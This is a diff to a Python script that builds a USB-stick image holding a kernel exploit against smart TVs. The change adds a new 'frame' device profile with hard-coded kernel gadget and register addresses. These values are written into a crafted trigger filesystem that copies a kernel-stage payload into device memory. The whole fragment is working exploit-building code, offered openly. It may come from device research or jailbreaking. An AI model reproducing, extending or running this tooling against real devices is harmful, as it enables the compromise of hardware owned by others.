@@ -229,7 +229,7 @@ def main():
     ap.add_argument("--out", default="out/tv-usb-stick.img")
     ap.add_argument("--trigger", help="pre-built trigger filesystem image (default: plain exFAT)")
     ap.add_argument("--trigger-mb", type=int, default=8, help="p1 size (default: 8 MiB)")
-    ap.add_argument("--exploit-profile", choices=("tv", "lab-dropbear", "q800t"),
+    ap.add_argument("--exploit-profile", choices=("tv", "lab-dropbear", "q800t", "frame"),
                     help="build the complete cave-copy trigger automatically")
     ap.add_argument("--craft-num-ext", type=int, default=None,
                     help="build p1 with tools/mk_trigger.py instead of using --trigger: "
@@ -281,7 +281,7 @@ def main():
         cave_blob = os.path.join(td, "cave-blob.bin")
         trig_src = os.path.join(td, "p1.img")
         stage_profile = args.exploit_profile
-        cave_profile = {"tv": "tv", "q800t": "nike"}.get(stage_profile, "lab")
+        cave_profile = {"tv": "tv", "q800t": "nike", "frame": "frame"}.get(stage_profile, "lab")
         stage_cmd = [sys.executable, os.path.join(here, "build_kernel_stage.py"),
                      "--profile", stage_profile, "--out", stage_bin]
         if args.beacon:
@@ -291,15 +291,20 @@ def main():
              "--profile", cave_profile, "--payload", stage_bin, "--out", cave_blob])
         num_ext = math.ceil((1420 + os.path.getsize(cave_blob)) / 30) + 1
         constants = {
-            "tv": {"ldm": 0xC053107C},
-            "nike": {"ldm": 0xC05455BC},
-            "lab": {"ldm": 0xC04DD17C},
+            "tv": {"ldm": 0xC053107C, "r5": None},
+            "nike": {"ldm": 0xC05455BC, "r5": None},
+            "frame": {"ldm": 0xC0733F3C, "r5": 0xC00083D8},
+            "lab": {"ldm": 0xC04DD17C, "r5": None},
         }[cave_profile]
         trigger_cmd = [sys.executable, os.path.join(here, "mk_trigger.py"), trig_src,
                        "--size-mb", str(args.trigger_mb), "--num-ext", str(num_ext),
                        "--put", "528:c00083d8", "--put", "548:c0008428",
                        "--put", "552:c0008e00", "--put", f"556:{constants['ldm']:08x}",
                        "--inject-allow-zero", f"1420:{cave_blob}"]
+        if constants.get("r5") is not None:
+            # frame profile: the copy window takes the destination from r5
+            trigger_cmd[trigger_cmd.index("--inject-allow-zero"):trigger_cmd.index("--inject-allow-zero")] = \
+                ["--put", f"524:{constants['r5']:08x}"]
         run(trigger_cmd)
         trig_mb = args.trigger_mb
         print(f"[+] exploit profile {args.exploit_profile}: num_ext={num_ext}, "
